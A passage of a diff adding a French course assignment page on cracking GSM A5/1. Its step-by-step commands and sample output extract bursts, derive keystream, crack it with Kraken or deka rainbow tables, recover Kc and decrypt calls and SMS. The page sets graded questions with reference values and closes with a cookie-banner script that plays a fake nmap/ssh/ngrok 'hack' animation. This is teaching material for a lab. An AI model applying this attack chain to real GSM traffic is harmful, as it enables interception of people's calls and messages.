+<span id="cb7-5"><a href="#cb7-5" aria-hidden="true" tabindex="-1"></a><span class="ex">...</span> <span class="er">(</span><span class="ex">116,</span> 100, 108, 132, 140 de même<span class="kw">)</span></span></code></pre></div>
+<p>Ce second disque (SSD/NVMe conseillé) est ce que Kraken et deka
+lisent ensuite.</p>
+<h3 id="23-kraken-cpu">2.3 Kraken (CPU)</h3>
+<p><strong>Kraken</strong> casse A5/1 sur <strong>CPU</strong>, une
+machine, à partir d'un keystream connu, en lisant le second disque
+indexé :</p>
+<pre><code>$ git clone https://github.com/JPaulMora/kraken &amp;&amp; cd kraken &amp;&amp; make
+$ ./kraken ma_capture.kc /mnt/tables/gsm/           # affiche la clé, ou rien si miss</code></pre>
+<h3 id="24-deka-gpu-opencl--serveur-sur-6666">2.4 deka (GPU, OpenCL) —
+serveur sur <code>:6666</code></h3>
+<p>Kraken-CPU met des minutes par bloc ; <strong>deka</strong> fait la
+même recherche sur <strong>GPU</strong> en secondes. deka (version
+utilisée sur le banc, dépôt <a
+href="https://github.com/bbaranoff/deka">bbaranoff/deka</a>),
+<code>pyopencl</code> requis :</p>
+<pre><code>$ git clone https://github.com/bbaranoff/deka &amp;&amp; cd deka
+$ # delta_client.h : files[] / offsets[] / devs[] — une entrée par table RÉELLEMENT indexée
+$ # vankusconf.py : mytables = [...]   (même ordre que files[]; ne lister que les ids indexés)
+$ # delta_binary.h : mBlockIndex / mPrimaryIndex dimensionnés via `bc` sur la taille des .idx
+$ export PYOPENCL_CTX=&quot;0:0&quot;    # évite la question du device
+$ ./genkernel32.sh &gt; slice.c   # noyau OpenCL (AMD) ; Nvidia : patch &#39;unsigned long long&#39; → &#39;ulong&#39;
+$ sed -i -e &quot;s/3.5m/3.12/g&quot; Makefile &amp;&amp; make
+$ python3 paplon.py            # le répartiteur (écoute :6666)
+$ python3 oclvankus.py         # le kraken GPU (un par device OpenCL)
+$ python3 delta_client.py      # le client delta (tables différentielles)
+$ telnet localhost 6666        # test : crack &lt;burst&gt; → Found … @ … (table:…)</code></pre>
+<p>Sur la démo du banc : un portable <strong>RTX 4090</strong>, ~1 s par
+lookup. C'est l'ordre de grandeur qui rend l'attaque
+<em>interactive</em> au lieu de <em>nocturne</em>.</p>
+<hr />
+<h2 id="3-la-capture--deux-côtés-nettement-séparés">3. La capture — deux
+côtés, nettement séparés</h2>
+<p>Tout le dispositif repose sur une <strong>asymétrie</strong> :
+l'enseignant détient tout, l'étudiant ne reçoit qu'un fichier. Les deux
+rôles ne se croisent jamais.</p>
+<h3 id="①-côté-enseignant--génération-il-a-le-banc-le-ki-le-hlr">① Côté
+enseignant — génération (il a le banc, le Ki, le HLR)</h3>
+<p>Chiffrement en A5/1 par défaut dès que le <code>mobile</code>
+s'authentifie en COMP128v1 (il faut
+<code>osmocom-bb-host &gt;= 0.2.0+git202612111927</code> : avant,
+COMP128v1 était jeté au link statique, pas de SRES, pas de Kc, pas
+d'A5/1). L'enseignant pose un <strong>Ki secret par étudiant au
+HLR</strong>, puis <strong>forge les copies</strong> : pas besoin de
+rejouer un appel à chaque fois — on capture <strong>une fois</strong> la
+session <strong>en clair</strong> (le même audio), et pour chaque Kc on
+<strong>re-chiffre hors-ligne</strong>
+(<code>burst_chiffré = burst_clair ⊕ A5/1(Kc, FN)</code>) puis on
+<strong>forge l'I/Q</strong> — on remodule en un <code>.cfile</code>
+synthétique <strong>sans jamais émettre d'onde</strong> (<em>Nohl, minus
+the waves, by forging I/Q</em>). Un seul script, lancé sur le banc, sort
+les N copies <strong>uniques</strong> et la table de correction :</p>
+<pre><code>$ osmo-dm-genere --audio clair_ref.cfile --etudiants liste_ki.txt --out copies/
+  → copies/etudiant_01.cfile … etudiant_30.cfile      (N copies uniques, forge I/Q)
+  → table_kc.txt   (n → Kc)                            (la clé de correction, jamais distribuée)
+
+# ce qu&#39;il fait, par étudiant :
+kc = osmo-auc-gen -2 -a comp128v1 -k &lt;Ki_etudiant&gt; -r $RAND         # Kc, connu du seul enseignant
+forge_iq clair_ref.cfile --kc $kc --fn0 $FN0 -o copies/etudiant_$n.cfile    # ⊕ A5/1, module l&#39;I/Q
+echo &quot;$n $kc&quot; &gt;&gt; table_kc.txt</code></pre>
+<p>Les copies <strong>ne se partagent pas</strong> (D1–D8 diffèrent d'un
+étudiant à l'autre) et la correction se réduit à comparer le Kc rendu à
+<code>table_kc.txt</code>.</p>
+<h3 id="②-côté-étudiant--ce-que-vous-recevez-uniquement-le-cfile">② Côté
+étudiant — ce que vous recevez (uniquement le <code>.cfile</code>)</h3>
+<p><strong>Un seul fichier : votre <code>.cfile</code>.</strong> Pas le
+Ki, <strong>pas d'accès au HLR</strong>, pas de <code>mobile.cfg</code>,
+rien d'autre que la capture — une session chiffrée A5/1 (ARFCN
+<strong>514</strong>, DCS 1800, 1 083 333 éch/s), I/Q forgé,
+<strong>sans radio</strong>. Le RAND de l'authentification y est en
+clair, mais <strong>sans le Ki, pas de Kc</strong> : il faut le
+<strong>casser</strong>. Tout ce qui suit (§4) part de ce seul
+fichier.</p>
+<hr />
+<h2 id="4-lattaque-pas-à-pas">4. L'attaque, pas à pas</h2>
+<p>Chaque étape porte une <strong>question</strong> (D1 à D8) : la
+réponse est la <strong>valeur que produit votre crack sur votre
+capture</strong>. Comme le Ki vous est caché, ces valeurs ne se devinent
+pas — il faut les avoir obtenues. Rendez-les dans l'ordre, chacune avec
+sa source (la commande, la trace).</p>
+<blockquote>
+<p><strong>Deux chemins, mêmes valeurs.</strong> Soit vous lancez
+<code>a51_tools</code> de bout en bout (§7) — il pilote
+<strong>deka</strong> sur GPU ; soit vous faites tout <strong>à la main
+avec Kraken</strong> (CPU), comme ci-dessous. Le résultat et la preuve
+sont identiques : choisissez selon ce que vous avez installé.</p>
+</blockquote>
+<h3 id="41-repérer-le-canal-dédié-wireshark">4.1 Repérer le canal dédié
+(Wireshark)</h3>
+<p>Un <strong>Immediate Assignment</strong> (CCCH) → <em>Channel
+Description</em> : le canal est un <strong>SDCCH/8 sur le TS1</strong>.
+Sa SACCH porte le SI5/SI6, répété toutes les 102 trames.</p>
+<blockquote>
+<p><strong>D1 — le canal.</strong> Dans l'Immediate Assignment de
+<strong>votre</strong> capture, relevez le <em>Channel Description</em>
+: type de canal, TS, sous-canal, TSC. (Attendu : un SDCCH/8.) Sur quel
+ARFCN et à quelle cadence d'échantillonnage lisez-vous le
+<code>.cfile</code> ?</p>
+</blockquote>
+<h3 id="42-extraire-les-bursts-chiffrés-c1c0">4.2 Extraire les bursts
+chiffrés (C1/C0)</h3>
+<p>On sort les bursts <strong>sans la clé</strong> (<code>-p</code>, pas
+de <code>-e/-k</code>), on garde le bloc SI5 chiffré (C1 = 1ᵉʳ, C0 =
+suivants), 114 bits chacun avec son <code>framecount</code> :</p>
+<pre><code>$ grgsm_decode -c record.cfile -s 1083333 -a 514 -m SDCCH8 -t 1 -p &gt; chiffre.bursts
+C1 862446 1332352: 0100101000101111110110100100101110000001010100001001001111110010...
+C0 862449 1332451: 0111111100101101000011000011011100010011101000110100101110010010...</code></pre>
+<blockquote>
+<p><strong>D2 — un burst chiffré.</strong> Donnez le
+<strong>framecount</strong> et les <strong>114 bits</strong> du premier
+burst chiffré (C1) du bloc SI5 de votre SACCH. Ces bits sont uniques à
+votre capture : on ne les devine pas.</p>
+</blockquote>
+<h3 id="43-le-plaintext-connu--si5-ta-remis-à-0">4.3 Le plaintext connu
+— SI5, TA remis à 0</h3>
+<p>Le BCCH (clair) donne le SI5. On relève ses 23 octets et on
+<strong>force le Timing Advance à 0</strong> :</p>
+<pre><code>$ grgsm_decode -c record.cfile -s 1083333 -a 514 -m BCCH_SDCCH4 -t 0 -v   # SI en clair
+TA : 0001030349061d9f6d1810800000000000000000000000
+0  : 0000030349061d9f6d1810800000000000000000000000   ← plaintext connu</code></pre>
+<blockquote>
+<p><strong>D3 — le plaintext.</strong> Les <strong>23 octets</strong> du
+SI5 lu en clair sur le BCCH, <strong>Timing Advance ramené à 0</strong>.
+Pourquoi a-t-on le droit de forcer le TA à 0 ?</p>
+</blockquote>
+<h3 id="44-ré-encoder-si5-en-bursts-gsm-0503">4.4 Ré-encoder SI5 en
+bursts (GSM 05.03)</h3>
+<p><code>gsmcode.py</code> (validé au bit près vs GSMFramecoder) : Fire
+(224,184) + tail + convolutif ½ (K=5) + entrelacement → les <strong>4
+bursts</strong> de 114 bits du bloc.</p>
+<pre><code>$ python gsmcode.py 0000030349061d9f6d1810800000000000000000000000
+Burst4: 1100000011001001000001010000100101010000000000000001000000010101...</code></pre>
+<blockquote>
+<p><strong>D4 — le ré-encodage.</strong> Les <strong>114 bits</strong>
+du <em>Burst 4</em> obtenu en ré-encodant ce SI5 (GSM 05.03 : Fire
+224,184 + convolutif ½ + entrelacement). Quelle commande les produit
+?</p>
+</blockquote>
+<h3 id="45-xor-chiffré--clair--keystream">4.5 XOR chiffré ⊕ clair =
+keystream</h3>
+<pre><code>$ cd kraken/Utilities &amp;&amp; python xor.py &lt;C0_862449&gt; &lt;Burst4&gt;
+→ 1011111111100100000010010011111001000011101000110101101110000111...</code></pre>
+<blockquote>
+<p><strong>D5 — le keystream.</strong> Les <strong>114 bits</strong> de
+keystream = burst chiffré (D2/C0) ⊕ burst clair (D4). C'est l'entrée du
+cracker : sans le Ki, c'est le seul moyen d'en obtenir.</p>
+</blockquote>
+<h3 id="46-cracker-le-keystream--kraken-cpu-ou-deka-gpu">4.6 Cracker le
+keystream — Kraken (CPU) ou deka (GPU)</h3>
+<p>Même interface, deux moteurs : <strong>Kraken</strong> cherche sur
+CPU (minutes), <strong>deka</strong> sur GPU (secondes). On soumet le
+keystream, on récupère l'état interne et sa position.</p>
+<pre><code>$ telnet localhost 6666                           # deka (GPU) ; ou ./kraken (CPU)
+crack 101111111110010000001001001111100100001110100011010110111000011110110011001101000000011000110010110100000100011000
+Cracking #1 …
+Found D5EB21665D2B8F25 @ 13 #1 (table:172)    # état interne (hex) @ position 13
+# convertir hex → décimal + &#39;x&#39; : D5EB21665D2B8F25 → 15414450873139171109x</code></pre>
+<blockquote>
+<p><strong>Une « Found » n'est pas une preuve.</strong> Hit ~22–24 % par
+table ; un burst bruité → keystream faux → aucun hit. On crack souvent
+plusieurs blocs. <strong>Seul <code>find_kc</code>
+confirme.</strong></p>
+</blockquote>
+<blockquote>
+<p><strong>D6 — l'état interne.</strong> Ce que <strong>deka</strong> a
+retourné : l'<strong>état 64 bits</strong> (hex), sa <strong>position
+<code>@ bitpos</code></strong> et le <strong>numéro de table</strong>.
+Combien de blocs avez-vous dû soumettre avant un <em>Found</em> ?</p>
+</blockquote>
+<h3 id="47-remonter-au-kc-find_kc">4.7 Remonter au Kc (find_kc)</h3>
+<p>L'état (décimal + <code>x</code>), la position, le framecount craqué,
+puis une <strong>2ᵉ trame</strong> pour valider :</p>
+<pre><code>$ ./find_kc 15414450873139171109x 13 1332451 1332352 011010100011101111111010011110011010000110010000000100111001100010100111111011111000110000011010101011010001010111
+KC(0): b7 09 2a b2 c9 5c 86 32   mismatch
+KC(1): 1e f0 0b ab 3b ac 70 02   *** MATCHED ***
+KC(2): 9f 5b 40 35 57 b2 96 4d   mismatch   …  (21 candidats, un seul MATCHED)</code></pre>
+<blockquote>
+<p><strong>D7 — le Kc.</strong> Le <strong>Kc confirmé</strong> par
+<code>find_kc</code>, avec l'<strong>état</strong> (décimal +
+<code>x</code>), le <strong>bitpos</strong> et les <strong>deux
+framecounts</strong> que vous lui avez passés. C'est la valeur que
+l'enseignant recoupe avec le Ki secret : impossible à inventer sans
+l'avoir cassée.</p>
+</blockquote>
+<h3 id="48-déchiffrer-toute-la-session">4.8 Déchiffrer toute la
+session</h3>
+<p>Avec le Kc, on rejoue A5/1 sur chaque trame.
+<code>grgsm_decode -e</code> déchiffre le <strong>TCH/F</strong> et sort
+la voix :</p>
+<pre><code>$ grgsm_decode -c record.cfile -s 1083333 -a 514 -m TCH_F -t 2 \
+               -e A5_1 -k 1e:f0:0b:ab:3b:ac:70:02 -o decrypted.au.gsm
+$ gapk -I decrypted.au.gsm -f gsm -o appel.wav -F rawpcm-s16le   # écoutable</code></pre>
+<blockquote>
+<p><strong>D8 — la session en clair.</strong> Déchiffrez avec votre Kc :
+donnez le <strong>texte du SMS</strong> (ou le contenu d'une trame de
+signalisation) obtenu. La preuve finale que le Kc est le bon.</p>
+</blockquote>
+<p>La signalisation, les SMS, tout le reste de la session se déchiffre
+avec le même Kc.</p>
+<hr />
+<h2 id="5-la-vérification-côté-enseignant">5. La vérification (côté
+enseignant)</h2>
+<p>Comme l'étudiant <strong>n'a pas le Ki</strong>, il ne peut pas
+raccourcir : son Kc ne peut venir que des tables. L'enseignant, lui,
+détient le Ki et vérifie en une ligne que le Kc rendu est bien celui de
+la session (Ki secret de l'étudiant + RAND lu dans la capture). Sur le
+banc de référence (Ki <code>…dd0201</code>, RAND <code>3dea35c8…</code>)
+:</p>
+<pre><code>$ osmo-auc-gen -2 -a comp128v1 -k 00112233445566778899aabbccdd0201 -r 3dea35c8fd1f4333cf7d6e6eb78d5292
+SRES: 95a9fecf   Kc: 90eebce57260ec00</code></pre>
+<p><strong>Pourquoi c'est insoluble sans casser.</strong> Avec le Ki,
+tout se simule : le Kc (COMP128), le keystream (A5/1 déroulé), l'état
+<code>@ bitpos</code>, les bursts chiffrés. C'est précisément pour ça
+que le Ki est <strong>retiré</strong> : privé de lui, le seul chemin
+vers le Kc passe par la capture → XOR → <strong>tables</strong> →
+<code>find_kc</code>. Pour écarter une copie qui aurait deviné le Kc,
+l'enseignant exige aussi la <strong>trace</strong> : l'état interne
+<code>@ bitpos</code> et le framecount rendus doivent, rejoués par A5/1,
+redonner le keystream <code>= bursts chiffrés de la capture ⊕ SI5</code>
+— ce qui enchaîne la réponse à <strong>la vraie capture</strong>, pas à
+un Kc sorti d'ailleurs. (Note : A5/1 n'utilise que 54 des 64 bits du Kc
+utile ; COMP128v1 met les 10 bits de poids faible à zéro — on les
+retrouve dans la clé.)</p>
+<hr />
+<h2 id="6-pourquoi-un-llm-souffre-ici">6. Pourquoi un LLM souffre
+ici</h2>
+<p>Les questions du TP (<code>c54x.org/tp</code>) sont fermées et
+vérifiables, mais un agent déterminé finit par y répondre. <strong>Pas
+celle-ci :</strong></p>
+<ul>
+<li>l'<strong>infrastructure</strong> — deka/Kraken sur
+<code>:6666</code> <strong>et ~4 To de tables</strong> sur du LVM
+rapide, un GPU — ne s'invente pas et ne se télécharge pas en une réponse
+;</li>
+<li>le hit est <strong>probabiliste</strong> (~22 % / table) et un seul
+burst bruité tue le bloc ;</li>
+<li>le ré-encodage SI5 doit être <strong>juste au bit près</strong> (GSM
+05.03) ;</li>
+<li>la preuve vient de la <strong>capture réelle</strong> : le RAND, le
+TMSI et l'IMSI de la copie doivent apparaître dans des trames cohérentes
+avec la variante. <strong>Forger un PCAP GSM valide avec le bon Kc
+revient à faire tourner le banc.</strong></li>
+</ul>
+<p>Produire la réponse est difficile ; la vérifier
+(<code>Kc == COMP128v1(Ki, RAND)</code>) est trivial. C'est le même pari
+que Nohl en 2010 : le secret ne tient pas à la difficulté du calcul,
+mais à qui a payé la mémoire d'avance.</p>
+<blockquote>
+<p><strong>You want to use deka, Kraken or Behemoth?… use an
+LLM!</strong> Le modèle souffre à <em>produire</em> la réponse — mais
+pour <em>monter la plomberie</em>, c'est l'outil rêvé : Behemoth n'est
+plus maintenu, les patchs Kraken traînent épars, deka veut de l'OpenCL
+qui compile. Laissez le LLM défricher tout ça, adapter les scripts, lire
+la norme. Il vous <strong>amène au banc</strong> ; il ne <strong>casse
+pas à votre place</strong>, parce que la preuve (D1–D8), elle, ne sort
+que de votre capture. C'est ça, l'ère post-LLM : il vous fait gagner les
+heures d'installation, pas les heures de vérité.</p>
+</blockquote>
+<hr />
+<h2 id="7-automatiser--a51_tools">7. Automatiser : a51_tools</h2>
+<blockquote>
+<p><strong>Sur le banc, tout est déjà en place.</strong> kraken
+<strong>et</strong> deka sont installés et la chaîne
+<code>a51_tools</code> est <strong>opérationnelle</strong> (testée, pas
+théorique) : côté enseignant elle <strong>forge les copies</strong> et
+<strong>corrige</strong> ; côté étudiant qui dispose de l'infra, elle
+<strong>casse</strong> de bout en bout. La barrière des ~4 To + GPU ne
+pèse que sur qui n'a <strong>pas</strong> le banc — c'est tout l'intérêt
+du DM.</p>
+</blockquote>
+<p>De bout en bout depuis la capture (deka doit tourner, port 6666)
+:</p>
+<pre><code>$ cd a51_tools &amp;&amp; python crack_all.py /root/record.cfile -plain si5
+[15:54:48] NOUVEAU BURST : SDCCH/8 (la ou vit le SI5)
+[15:54:52] AUTO extraction : grgsm_decode -t 1 SDCCH8 -c 514 1083333 record.cfile
+[15:55:28] lot 1 : 3 keystreams soumis, attente des résultats…
+[15:55:31] derive @15 → decode a5 SDCCH8 → *** Kc = 1e f0 0b ab 3b ac 70 02 ***</code></pre>
+<table>
+<thead>
+<tr>
+<th>fichier</th>
+<th>rôle</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>ciphereds.py</code></td>
+<td>charge les bursts chiffrés, regroupés en blocs de 4</td>
+</tr>
+<tr>
+<td><code>plaintexts.py</code></td>
+<td>catalogue de plaintext connu (fill / SI5 / SI6) ré-encodé</td>
+</tr>
+<tr>
+<td><code>gsmcode.py</code></td>
+<td>codeur GSM 05.03 (validé au bit près vs GSMFramecoder)</td>
+</tr>
+<tr>
+<td><code>crack.py</code></td>
+<td>attaque un bloc : XOR → deka → <code>find_kc</code></td>
+</tr>
+<tr>
+<td><code>crack_all.py</code></td>
+<td>de bout en bout : extraction, crack en masse, croisement,
+déchiffrement</td>
+</tr>
+</tbody>
+</table>
+<blockquote>
+<p><strong><code>crack_all.py</code> n'est pas un raccourci.</strong>
+L'automatisation <strong>exige deka installé et lancé</strong> (les ~4
+To de tables, un GPU, le port <code>:6666</code>) : elle orchestre
+l'attaque, elle ne supprime pas la barrière. Pas de bouton magique —
+c'est voulu. (Côté enseignant, à l'inverse, rien de tout ça : il détient
+le Ki, donc il valide le Kc en une ligne <code>osmo-auc-gen</code>.
+L'asymétrie est le sujet.)</p>
+</blockquote>
+<hr />
+<h2 id="prérequis--liens">Prérequis &amp; liens</h2>
+<ul>
+<li><strong>Tables arc-en-ciel A5/1</strong> — opensource.srlabs.de
+(projet TMTO) : <strong>40 fichiers <code>.dlt</code>, ~1,7 To</strong>
+; MD5 sur <code>jenda.hrach.eu/f2/tables.txt</code>. Index sur disque
+via <code>TableConvert</code>/<code>install.py</code> ≈ autant → ~4
+To.</li>
+<li><strong>gr-gsm</strong> — <code>grgsm_decode</code>,
+<code>grgsm_livemon</code>.</li>
+<li><strong>behemoth</strong> — crée le <strong>second disque</strong>
+(l'index) à partir des <code>.dlt</code> ; écrit <strong>en
+brut</strong> sur le device (⚠ mauvais <code>sdX</code> = disque
+effacé). Dans le dépôt Kraken de joswr1ght : <a
+href="https://github.com/joswr1ght/kraken/blob/master/indexes/Behemoth.py">github.com/joswr1ght/kraken</a>.</li>
+<li><strong>Kraken</strong> — cracker CPU + <code>Utilities/</code>
+(<code>xor.py</code>, <code>find_kc</code>) : <a
+href="https://github.com/JPaulMora/kraken">github.com/JPaulMora/kraken</a>.</li>
+<li><strong>deka</strong> — cracker OpenCL (GPU), serveur
+<code>:6666</code> : <code>paplon.py</code> / <code>oclvankus.py</code>
+/ <code>delta_client.py</code>. Version du banc : <a
+href="https://github.com/bbaranoff/deka">github.com/bbaranoff/deka</a>.
+Références d'origine : <a
+href="http://jenda.hrach.eu/p/deka">jenda.hrach.eu/p/deka</a> (source),
+fork patché <a
+href="https://github.com/0x7678/typhon-vx">0x7678/typhon-vx</a>.</li>
+<li>Outils de bout en bout : <a
+href="https://github.com/bbaranoff/a51_tools">github.com/bbaranoff/a51_tools</a>.</li>
+<li>Installation complète (TableConvert/install.py, delta_config.h,
+build deka, pipeline) : <strong><a
+href="https://pl4y.store/sdr/fr/2G/a51">pl4y.store/sdr</a></strong>.</li>
+</ul>
+<p><em>Le banc, l'émulation Calypso et le TP : <a
+href="https://c54x.org/tp">c54x.org/tp</a>. Le cours :
+bbaranoff.github.io/cours/telco.</em></p>
+<!--c3-cookies-->
+<!-- tools/site-cookies.html: the cookie banner of the SITE (c54x.org), not of the talk: tools/deploy.sh puts it
+     in the talk.html it sends, before </body>, and tools/cookies.py in the other pages that carry it (about).
+     The site sets no cookie (curl -sI https://c54x.org/: no Set-Cookie) and tracks nobody: the banner says so.
+     « OK » is kept in localStorage, which is not a cookie either (value ok2 since the banner offers the intro:
+     who had said OK to the first banner is shown the new one once).
+     « watch intro »: a box the visitor ticks (never ticked for them). Then OK plays a terminal gag, all of it
+     drawn by the script below: a pretend nmap of the visitor's own address, a pretend ssh, a pretend ngrok.
+     The address shown is the visitor's real public one, and the banner warns them of it before they tick.
+     NOTHING is scanned or contacted: the address is read from Cloudflare's own /cdn-cgi/trace on this site
+     (the visitor's browser asking c54x.org « what is my address »), shown to them only, kept nowhere.
+     The last line says it was a joke. Also played by the address ending in #intro.
+     It also carries « sign in / sign up » (top right of every page but the slides): the web console, /web. -->
+<style>
+#c3-cookies { position: fixed; left: 24px; right: 24px; bottom: 24px; z-index: 1000; display: none; align-items: center; gap: 24px;
+  padding: 16px 22px; background: #001300; color: #ebedf0; border: 2px solid #75b44b; font: 18px/1.4 Hack, monospace; }
+#c3-cookies.on { display: flex; }
+#c3-cookies b { color: #ffbc40; }
+#c3-cookies span { flex: 1; }
+#c3-cookies label { flex: none; display: flex; align-items: center; gap: 8px; color: #F28931; font-weight: 700; cursor: pointer; white-space: nowrap; }
+#c3-cookies .intro { flex: none; width: min(420px, 100%); }
+#c3-cookies small { display: block; margin-top: 6px; font-size: 12px; line-height: 1.35; font-weight: 400; color: #9fc9a8; }
+#c3-cookies input { width: 20px; height: 20px; accent-color: #F28931; cursor: pointer; }
+#c3-cookies button { font: inherit; font-weight: 700; padding: 8px 20px; background: #75b44b; color: #001300; border: 0; cursor: pointer; }
+@media (max-width: 700px) { #c3-cookies { flex-wrap: wrap; gap: 12px; font-size: 15px; } }
+#c3-intro { position: fixed; inset: 0; z-index: 2000; background: #001300; color: #ebedf0; overflow: auto; cursor: pointer;
+  padding: 5vh 5vw; font: clamp(13px, 1.25vw + 6px, 22px)/1.45 Hack, "DejaVu Sans Mono", monospace; }
+#c3-intro pre { margin: 0; font: inherit; color: inherit; background: none; border: 0; padding: 0; white-space: pre-wrap; word-break: break-all; }
+#c3-intro .g { color: #75b44b; } #c3-intro .b { color: #4aa3ff; } #c3-intro .r { color: #ff4a3a; } #c3-intro .y { color: #ffbc40; }
+#c3-intro .d { color: #9fc9a8; } #c3-intro .o { color: #F28931; font-weight: 700; }
+#c3-intro .cur { display: inline-block; width: .6em; height: 1.05em; vertical-align: text-bottom; background: #75b44b; animation: c3-blink 1s steps(1) infinite; }
+@keyframes c3-blink { 50% { opacity: 0; } }
+#c3-auth { position: fixed; top: 14px; right: 18px; z-index: 900; display: flex; gap: 8px; font: 700 15px/1 Hack, monospace; }
+#c3-auth a { padding: 8px 12px; text-decoration: none; border: 2px solid #F28931; background: #001300; color: #F28931; }
+#c3-auth a.up { background: #F28931; color: #001300; }
+@media (max-width: 700px) { #c3-auth { position: absolute; top: 8px; right: 8px; font-size: 13px; } }
+@media print { #c3-cookies, #c3-intro, #c3-auth { display: none !important; } }
+</style>
+<div id="c3-cookies" role="region" aria-label="Cookies">
+  <span><b>Cookies:</b> none, unless you sign in to the web console (then two: your session). No tracker, no analytics. Your OK is kept in your browser's local storage, nowhere else.</span>
+  <div class="intro">
+    <label><input type="checkbox" id="c3-watch"> watch intro</label>
+    <small><b>Warning:</b> the intro prints your real public IP address on your screen. It is the address every website you visit already sees, as a « what is my IP » page shows you. Here it is read from Cloudflare (which serves this site), shown to you only, and stored nowhere.</small>
+  </div>
+  <button type="button">OK</button>
+</div>
+<script>
+(function () {
+  // sign in / sign up, top right of every page (not over the slides): the web console of the bench (/web).
+  // Signed in (marker cookie c54x_in, left by the sign-in): the console and sign out instead.
+  if (!document.querySelector('.reveal') && !document.getElementById('c3-auth')) {
+    var n = document.createElement('nav'), dedans = /(?:^|;\s*)c54x_in=1/.test(document.cookie);
+    n.id = 'c3-auth'; n.setAttribute('aria-label', 'Web console');
+    (dedans ? [['web console', '/web/', 'up'], ['sign out', '/web/_auth/signout', '']]
+            : [['sign in', '/web/_auth/', ''], ['sign up', '/web/_auth/signup', 'up']]).forEach(function (l) {
+      var a = document.createElement('a'); a.textContent = l[0]; a.href = l[1]; if (l[2]) a.className = l[2]; n.appendChild(a); });
+    document.body.appendChild(n);
+  }
+  var b = document.getElementById('c3-cookies'), vu = false;
+  try { vu = localStorage.getItem('c3-cookies') === 'ok2'; } catch (e) {}
+
+  // ---- the intro: a terminal that pretends. Nothing below opens a connection to the visitor.
+  function intro() {
+    if (document.getElementById('c3-intro')) return;
+    var o = document.createElement('div'); o.id = 'c3-intro'; o.setAttribute('role', 'dialog'); o.setAttribute('aria-label', 'Intro');
+    var pre = document.createElement('pre'), cur = document.createElement('span'); cur.className = 'cur';
+    o.appendChild(pre); pre.appendChild(cur); document.body.appendChild(o);
+    var fini = false, fast = window.matchMedia && matchMedia('(prefers-reduced-motion: reduce)').matches;
+    function close() { fini = true; o.remove(); document.removeEventListener('keydown', key);
+      if (location.hash === '#intro') try { history.replaceState(null, '', location.pathname + location.search); } catch (e) {} }   // so it can be played again
+    function key(e) { if (e.key === 'Escape' || e.key === 'Enter' || e.key === ' ') close(); }
+    o.addEventListener('click', close); document.addEventListener('keydown', key);
+    function put(cls, txt) { var s = document.createElement('span'); if (cls) s.className = cls; s.textContent = txt; pre.insertBefore(s, cur); o.scrollTop = o.scrollHeight; return s; }
+    function wait(ms) { return new Promise(function (ok) { setTimeout(ok, fast ? 0 : ms); }); }
+    async function type(txt) { for (var i = 0; i < txt.length && !fini; i++) { put('', txt[i]); await wait(35 + Math.random() * 70); } }
+    async function out(lines, ms) { for (var i = 0; i < lines.length && !fini; i++) { var l = lines[i]; put(l[0], l[1] + '\n'); await wait(ms); } }
+    function me() { put('g', 'nirvana'); put('', '@'); put('b', 'c54x.org'); put('', ':# '); }
+    function root(ip) { put('r', 'root'); put('', '@'); put('y', ip); put('', ':# '); }
+    function myip() {   // « what is my address », asked to this very site (Cloudflare's trace page): no third party
+      return fetch('/cdn-cgi/trace', { cache: 'no-store' }).then(function (r) { return r.text(); })
+        .then(function (t) { var m = /^ip=(.+)$/m.exec(t); return m ? m[1].trim() : 'your-public-ip'; })
+        .catch(function () { return 'your-public-ip'; });
+    }
+    (async function () {
+      var ip = await myip(), d = new Date(), pad = function (n) { return (n < 10 ? '0' : '') + n; };
+      var quand = d.getFullYear() + '-' + pad(d.getMonth() + 1) + '-' + pad(d.getDate()) + ' ' + pad(d.getHours()) + ':' + pad(d.getMinutes());
+      var port = 10000 + Math.floor(Math.random() * 9000);
+      await wait(500); me(); await wait(600); await type('nmap ' + ip); put('', '\n'); await wait(500);
+      await out([['d', 'Starting Nmap 7.94SVN ( https://nmap.org ) at ' + quand],
+                 ['', 'Nmap scan report for ' + ip], ['', 'Host is up (0.021s latency).'],
+                 ['d', 'Not shown: 999 filtered tcp ports (no-response)'],
+                 ['', 'PORT   STATE SERVICE']], 380);
+      put('', '22/tcp '); put('g', 'open'); put('', '  ssh\n'); await wait(700);
+      await out([['d', '\nNmap done: 1 IP address (1 host up) scanned in 4.20 seconds']], 500);
+      me(); await wait(500); await type('ssh root@' + ip); put('', '\n'); await wait(700);
+      put('', "root@" + ip + "'s password: "); await wait(900); await type('********'); put('', '\n'); await wait(600);
+      await out([['d', 'Last login: ' + d.toDateString() + ' from 10.99.0.2'], ['', '']], 300);
+      root(ip); await wait(600); await type('ngrok tcp 22'); put('', '\n\n'); await wait(700);
+      put('b', 'ngrok'); put('d', '                                            (Ctrl+C to quit)\n\n'); await wait(250);
+      await out([['', 'Session Status                '], ['', 'Account                       nirvana (Plan: Free)'],
+                 ['', 'Version                       3.14.1'], ['', 'Region                        Europe (eu)'],
+                 ['', 'Latency                       21ms'],
+                 ['', 'Web Interface                 http://127.0.0.1:4040'],
+                 ['y', 'Forwarding                    tcp://0.tcp.eu.ngrok.io:' + port + ' -> localhost:22'],
+                 ['', ''], ['d', 'Connections                   ttl     opn     rt1     rt5     p50     p90'],
+                 ['d', '                              1       1       0.00    0.00    0.00    0.00'], ['', '']], 220);
+      var st = pre.querySelectorAll('span'); for (var i = 0; i < st.length; i++) if (st[i].textContent === 'Session Status                \n') { st[i].textContent = 'Session Status                '; var on = document.createElement('span'); on.className = 'g'; on.textContent = 'online\n'; st[i].after(on); }
+      await wait(1400);
+      await out([['o', '# Just kidding. Nothing was scanned, nothing was opened: this was JavaScript, drawn in your own browser.'],
+                 ['o', '# Your address was shown to you only, and kept nowhere. Welcome to c54x.org.'],
+                 ['d', '\n[ click, Enter or Esc to close ]']], 500);
+    })();
+  }
+  if (location.hash === '#intro') intro();
+  window.addEventListener('hashchange', function () { if (location.hash === '#intro') intro(); });   // a link to #intro on the page
+  if (vu) return;
+  b.classList.add('on');
+  b.querySelector('button').addEventListener('click', function () {
+    try { localStorage.setItem('c3-cookies', 'ok2'); } catch (e) {}
+    b.classList.remove('on');
+    if (document.getElementById('c3-watch').checked) intro();
+  });
+})();
+</script>
+<!--/c3-cookies-->
+</body>
+</html>
